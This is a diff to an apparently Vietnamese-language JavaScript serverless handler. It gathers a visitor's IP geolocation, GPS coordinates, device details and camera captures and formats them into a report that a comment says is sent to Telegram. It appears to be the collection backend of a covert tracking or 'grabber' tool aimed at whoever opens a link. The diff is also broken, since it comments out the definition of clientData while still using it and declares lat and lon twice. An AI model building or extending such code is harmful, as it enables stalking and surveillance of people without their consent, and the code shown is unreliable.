@@ -15,8 +15,8 @@ export default async function handler(req) {
     const geoRes = await fetch(`https://freeipapi.com/api/json/${userIP}`);
     const geo = await geoRes.json();
 
-    const lat = geo.latitude || "0";
-    const lon = geo.longitude || "0";
+    const ipLat = geo.latitude ?? null;
+    const ipLon = geo.longitude ?? null;
     const address = `${geo.cityName || "Unknown"}, ${geo.regionName || "Unknown"}, ${geo.countryName || "Unknown"}`;
 
     // 2. NHẬN DỮ LIỆU TỪ CLIENT
@@ -50,8 +50,8 @@ export default async function handler(req) {
     }
 
 
-const body = await req.json();
-const clientData = body.clientData || {};
+//const body = await req.json();
+//const clientData = body.clientData || {};
 
 const lat = clientData.location?.lat;
 const lon = clientData.location?.lon;
@@ -71,6 +71,7 @@ const mapsURL = hasGPS
   ? `https://www.google.com/maps?q=${lat},${lon}`
   : "Không được cấp quyền GPS";
 
+
 const message = `
 🕒 Thời gian: ${clientData.time || "Unknown"}
 📱 Thiết bị: ${clientData.device || "Unknown"}
@@ -81,13 +82,14 @@ const message = `
 🌎 Quốc gia theo IP: ${geo.countryName || "Không xác định"}
 📍 Vĩ độ GPS: ${hasGPS ? lat : "Không có"}
 📍 Kinh độ GPS: ${hasGPS ? lon : "Không có"}
-🎯 Sai số GPS: ${Number.isFinite(accuracy) ? accuracy + " mét" : "Không xác định"}
+🎯 Sai số GPS: ${
+  Number.isFinite(accuracy)
+    ? accuracy + " mét"
+    : "Không xác định"
+}
 📌 Google Maps: ${mapsURL}
-`;
 
-📸 Camera: ${clientData.camera || "✅ Đã chụp thành công"}
-
-⚠️ Ghi chú: Thông tin có khả năng chưa chính xác 100%.
+⚠️ Ghi chú: Thông tin có thể chưa chính xác 100%.
 `.trim();
 
     // 5. GỬI ĐẾN TELEGRAM (Gửi Album ảnh kèm caption)
